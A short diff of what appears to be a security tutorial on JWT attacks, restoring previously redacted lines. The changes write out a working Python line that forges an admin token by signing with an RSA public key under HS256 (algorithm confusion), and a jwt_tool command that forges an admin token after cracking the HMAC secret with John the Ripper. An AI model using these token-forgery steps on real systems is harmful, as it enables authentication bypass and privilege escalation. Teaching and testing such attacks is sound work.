@@ -94,7 +94,7 @@ import jwt
 with open('public_key.pem', 'r') as f:
     public_key = f.read()
 payload = {'sub': 'admin', 'role': 'admin', 'iat': 1700000000, 'exp': 1900000000}
-token = <REDACTED>, public_key, algorithm='HS256')
+token = jwt.encode(payload, public_key, algorithm='HS256')
 print(token)
 "
 ```
@@ -158,7 +158,7 @@ john jwt.txt --wordlist=/usr/share/wordlists/rockyou.txt --format=HMAC-SHA256
 
 # Once secret is found, forge arbitrary tokens
 python3 jwt_tool.py <JWT_TOKEN> -S hs256 -p "discovered_secret" \
-  -I -pc role -pv admin -pc sub -pv "<EMAIL-REDACTED>"
+  -I -pc role -pv admin -pc sub -pv "admin@target.com"
 ```
 
 ## Key Concepts
